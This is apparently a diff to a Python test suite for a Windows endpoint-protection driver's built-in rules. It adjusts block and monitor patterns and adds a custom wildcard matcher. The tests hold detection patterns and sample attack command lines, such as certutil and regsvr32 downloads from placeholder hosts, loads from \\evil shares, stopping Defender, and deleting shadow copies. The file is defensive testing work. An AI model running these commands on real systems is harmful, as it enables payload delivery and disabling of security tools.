@@ -30,7 +30,7 @@ class FakeApiGuardClient:
     def __init__(self, *, version=None, anchor_pid: int = 0,
                  fail_open: int | None = None, fail_set_rules: int | None = None):
         self.version_info = {
-            "abi_version": 1, "driver_version": "1.7.2", "max_rules": 256,
+            "abi_version": 1, "driver_version": "1.7.3", "max_rules": 256,
             "max_events": 128, "event_batch": 16, "callback_mask": 0x3F,
             "max_owners": 2, "events_per_owner": 64,
         }
@@ -185,15 +185,15 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
 
     rules = builtin_system_rules()
     assert len(rules) == len(builtin_rule_summaries()) == 224
-    assert sum(1 for r in rules if r["action"] == "block") == 162
+    assert sum(1 for r in rules if r["action"] == "block") == 164
     counts = Counter((r["type"], r["action"]) for r in rules)
     assert counts[("process_access", "block")] == 54
     assert counts[("registry", "block")] == 20
-    assert counts[("process_create", "block")] == 88
+    assert counts[("process_create", "block")] == 90
     assert counts[("process_access", "monitor")] == 1
     assert counts[("registry", "monitor")] == 27
     assert counts[("process_create", "monitor")] == 17
-    assert counts[("kernel_image", "monitor")] == 7
+    assert counts[("kernel_image", "monitor")] == 5
     assert counts[("thread_create", "monitor")] == 10
     assert counts[("kernel_image", "block")] == 0
     assert counts[("thread_create", "block")] == 0
@@ -329,7 +329,7 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert r"HKLM\SOFTWARE\*Microsoft\Windows Defender*" in targets
     assert r"HKLM\SOFTWARE\*Microsoft\Windows\CurrentVersion\*Run*" in targets
     assert r"HKU\*\Software\Microsoft\Windows\CurrentVersion\*Run*" in targets
-    assert r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" in targets
+    assert r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon*" in targets
     assert r"HKLM\SYSTEM\CurrentControlSet\Control\Session Manager*" in targets
     assert r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache*" in targets
     assert r"HKLM\SYSTEM\CurrentControlSet\Control\Print\Monitors*" in targets
@@ -360,7 +360,15 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert userinit_block["value"] == "Userinit"
     assert userinit_block["operations"] == ["set_value"]
     assert any(r["type"] == "registry" and r["action"] == "monitor"
-               and r["target"].endswith(r"\CurrentVersion\Winlogon") for r in rules)
+               and r["target"].endswith(r"\CurrentVersion\Winlogon*") for r in rules)
+    # Round 16: trailing * on the Winlogon monitor also covers subkeys (Notify).
+    import fnmatch
+    winlogon_monitor = next(r for r in rules if r["type"] == "registry"
+                            and r["action"] == "monitor"
+                            and r["target"].endswith(r"\CurrentVersion\Winlogon*"))
+    assert fnmatch.fnmatchcase(
+        r"\registry\machine\software\microsoft\windows nt\currentversion\winlogon\notify",
+        ag.registry_pattern_to_native(winlogon_monitor["target"]).lower())
     # AppInit_DLLs/LoadAppInit_DLLs value write is blocked; COM per-user TreatAs
     # is blocked (no longer monitor-only).
     appinit_block = next(r for r in rules if r["type"] == "registry"
@@ -426,7 +434,9 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert ("*", "sc.exe", "*config*wscsvc*start*=*disabled*") in process_create_blocks
     assert ("*", "sc.exe", "*config*securityhealthservice*start*=*disabled*") in process_create_blocks
     assert ("*", "taskkill.exe", "*mssense.exe*") in process_create_blocks
-    assert ("*", "net*.exe", "*stop*windefend*") in process_create_blocks
+    assert ("*", "net*.exe", "*stop*w*defend*") in process_create_blocks
+    assert ("*", "net*.exe", "*stop*windefend*") not in process_create_blocks
+    # Round 16: net stop also accepts the service display name.
     # Taskkill blocks for MsMpEng / SecurityHealthService were retired because
     # process_access 0x7B already blocks terminate handles from every caller.
     assert ("*", "taskkill.exe", "*msmpeng.exe*") not in process_create_blocks
@@ -441,7 +451,7 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert ("winlogon.exe", "regsvr32.exe", "*") in process_create_blocks
     assert ("services.exe", "regsvr32.exe", "*") in process_create_blocks
     assert ("*", "wmic.exe", "*process*call*create*p*w*sh* -enc*") in process_create_blocks
-    assert ("*", "certutil.exe", "*-urlcache*://*") in process_create_blocks
+    assert ("*", "certutil.exe", "*urlcache*://*") in process_create_blocks
     assert ("*", "reg.exe", r"*delete*microsoft\windows defender*") in process_create_blocks
     for suffix in (r"\users\public\*", r"\windows\temp\*", r"\downloads\*", r"\appdata\*"):
         assert ("*", "sc.exe", "*binpath*" + suffix) in process_create_blocks
@@ -466,12 +476,22 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert ("*", "mshta.exe", r"*\\*") in process_create_blocks
     assert ("*", "mshta.exe", "*http*//*") not in process_create_blocks
     assert ("*", "mshta.exe", "*script:*") in process_create_blocks
-    assert ("*", "regsvr32.exe", "*/i:*://*") in process_create_blocks
+    assert ("*", "regsvr32.exe", "*?i:*://*") in process_create_blocks
+    assert ("*", "regsvr32.exe", r"*\\*") in process_create_blocks
+    assert ("*", "rundll32.exe", r"*\\*") in process_create_blocks
     assert ("*", "regsvr32.exe", r"*\users\public\*") in process_create_blocks
     assert fnmatch.fnmatchcase('regsvr32 /i:"https://x/a.sct" scrobj.dll',
-                               "*/i:*://*")
+                               "*?i:*://*")
+    assert fnmatch.fnmatchcase(r"regsvr32 -i:ftp://x/a.sct scrobj.dll",
+                               "*?i:*://*")
+    assert fnmatch.fnmatchcase(r"regsvr32 /i:C:\Windows\a.scr scrobj.dll",
+                               "*?i:*://*") is False
     assert fnmatch.fnmatchcase(r"mshta \\evil\share\a.hta", r"*\\*")
     assert not fnmatch.fnmatchcase(r"mshta C:\Users\a\a.hta", r"*\\*")
+    assert fnmatch.fnmatchcase(r"regsvr32 \\evil\share\a.dll", r"*\\*")
+    assert not fnmatch.fnmatchcase(r"regsvr32 C:\Users\a\a.dll", r"*\\*")
+    assert fnmatch.fnmatchcase(r"rundll32 \\evil\share\a.dll,Entry", r"*\\*")
+    assert not fnmatch.fnmatchcase(r"rundll32 C:\Users\a\a.dll,Entry", r"*\\*")
     for target in ("mshta.exe", "*script.exe", "regsvr32.exe", "schtasks.exe", "rundll32.exe"):
         assert ("*", target.lower(), r"*\downloads\*") in process_create_blocks
     assert ("*", "schtasks.exe", r"*\windows\temp\*") in process_create_blocks
@@ -583,12 +603,30 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert (r"hklm\system\currentcontrolset\services\*\parameters", "dllname") in reg_monitor_keys
     assert (r"hklm\system\currentcontrolset\services\*", "servicedll") in reg_monitor_keys
     # Fused registry monitor patterns: one wildcard rule now covers both the
-    # native and WOW6432Node / per-user variants.  Use fnmatch as a proxy for
-    # the driver's case-insensitive wildcard matcher (no [] in these rules).
-    import fnmatch
-
+    # native and WOW6432Node / per-user variants.  _wc mirrors the driver's
+    # case-insensitive wildcard matcher including 1.7.3 one-way separator
+    # matching: a '\' in the rule matches '\' or '/' in the text, while a '/'
+    # in the rule matches only '/'.
     def _wc(pattern: str, text: str) -> bool:
-        return fnmatch.fnmatchcase(text.lower(), pattern.lower())
+        p = pattern.lower()
+        t = text.lower()
+        prev = [False] * (len(t) + 1)
+        prev[0] = True
+        for pc in p:
+            cur = [False] * (len(t) + 1)
+            if pc == "*":
+                cur[0] = prev[0]
+                for j in range(1, len(t) + 1):
+                    cur[j] = prev[j] or cur[j - 1]
+            else:
+                for j in range(1, len(t) + 1):
+                    tc = t[j - 1]
+                    if prev[j - 1] and (
+                        pc == "?" or pc == tc or (pc == "\\" and tc == "/")
+                    ):
+                        cur[j] = True
+            prev = cur
+        return prev[len(t)]
 
     norm_reg_monitor_targets = {
         r["target"].lower() for r in normalized
@@ -694,8 +732,9 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert not _wc(sense_pattern, "taskkill /im MySenseApp.exe /f")
     assert not _wc(sense_pattern, "taskkill /im SenseHelper.exe /f")
     # certutil block covers inline/-split URL cache downloads and rejects safe queries.
-    cert_pattern = r"*-urlcache*://*"
+    cert_pattern = r"*urlcache*://*"
     assert _wc(cert_pattern, "certutil -urlcache -f http://x/a.exe a.exe")
+    assert _wc(cert_pattern, "certutil /urlcache -f http://x/a.exe a.exe")
     assert _wc(cert_pattern, "certutil -urlcache -split -f https://x/a.exe")
     assert _wc(cert_pattern, "certutil -urlcache -split -f ftp://x/a.exe")
     assert not _wc(cert_pattern, "certutil -hashfile C:\\Windows\\notepad.exe SHA256")
@@ -717,8 +756,25 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert not _wc(r"*://*", r"mshta C:\Users\a\x.hta")
     assert _wc(r"*\\*", r"mshta \\evil\share\x.hta")
     assert not _wc(r"*\\*", r"mshta C:\Users\a\x.hta")
-    assert _wc(r"*/i:*://*", 'regsvr32 /i:"ftp://x/a.sct" scrobj.dll')
-    assert not _wc(r"*/i:*://*", r"regsvr32 /i:C:\Windows\a.scr scrobj.dll")
+    assert _wc(r"*?i:*://*", 'regsvr32 /i:"ftp://x/a.sct" scrobj.dll')
+    assert _wc(r"*?i:*://*", "regsvr32 -i:https://x/a.sct scrobj.dll")
+    assert not _wc(r"*?i:*://*", r"regsvr32 /i:C:\Windows\a.scr scrobj.dll")
+    # Round 16: rule backslashes also match forward-slash paths (one-way).
+    assert _wc(r"*\users\public\*", "mshta C:/Users/Public/evil.hta")
+    assert _wc(r"*\downloads\*", "powershell -File C:/Users/a/Downloads/x.ps1")
+    assert _wc(r"*\windows\temp\*", "schtasks /create /tr C:/Windows/Temp/x.exe")
+    assert _wc(r"*\\*", "mshta //evil/share/x.hta")
+    assert _wc(r"*\\*", "regsvr32 //evil/share/x.dll")
+    assert _wc(r"*\\*", "rundll32 //evil/share/x.dll,Entry")
+    # One-way: a rule '/' switch never matches a path backslash.
+    assert not _wc(r"*/clear*", r"auditpol /restore /file:C:\clear-backup.csv")
+    assert _wc(r"*/clear*", "/clear /y")
+    assert not _wc(r"*/users/public/*", r"C:\Users\Public\x")
+    assert _wc(r"*stop*w*defend*", 'net stop "Windows Defender Antivirus Service"')
+    assert not _wc(r"*stop*w*defend*", "net stop Spooler")
+    # Round 16: Winlogon monitor trailing wildcard covers subkeys too.
+    assert _wc(r"\registry\machine\software\microsoft\windows nt\currentversion\winlogon*",
+               r"\Registry\Machine\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify")
     # Round 15: Add/Set/Remove-MpPreference exclusion families are monitored.
     for cmd in ("powershell Add-MpPreference -ExclusionPath C:\\x",
                 "powershell Set-MpPreference -ExclusionExtension .exe",
@@ -752,7 +808,9 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert _wc(r"*delete*shadows *", "vssadmin delete shadows /all /quiet")
     assert not _wc(r"*delete*shadows *", "vssadmin delete shadowstorage /for=C: /on=D:")
     assert _wc(r"*/clear*", "auditpol /clear /y")
+    assert _wc(r"*/clear*", r"C:\Windows\System32\auditpol.exe /clear /y")
     assert not _wc(r"*/clear*", r'auditpol /restore /file:C:\clear-backup.csv')
+    assert not _wc(r"*/clear*", "auditpol /set /subcategory:Logon /success:enable")
     # Round 14 detection fixes.
     assert _wc(r"*netfirewallprofile*enabled*false*",
                "Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled False")
@@ -776,9 +834,15 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     assert _wc(usf, r"\Registry\Machine\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders")
     assert _wc(usf, r"\Registry\User\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders")
     image_monitors = {(r["target"].lower(), r["value"]) for r in rules if r["type"] == "kernel_image"}
-    assert (r"*\users\public\*", "user") in image_monitors
-    assert (r"*\downloads\*", "user") in image_monitors
+    assert len(image_monitors) == 5
+    # Round 16 fusion: "" matches both kernel and user image kinds.
+    assert (r"*\users\public\*", "") in image_monitors
+    assert (r"*\downloads\*", "") in image_monitors
     assert (r"*\windows\temp\*", "user") in image_monitors
+    assert (r"*\temp\*", "kernel") in image_monitors
+    assert (r"*\appdata\*", "kernel") in image_monitors
+    assert (r"*\users\public\*", "user") not in image_monitors
+    assert (r"*\users\public\*", "kernel") not in image_monitors
     hive_targets = {
         r"\Registry\Machine\SAM*", r"\Registry\Machine\SECURITY*",
         r"\Registry\Machine\SYSTEM*", r"\Registry\*",
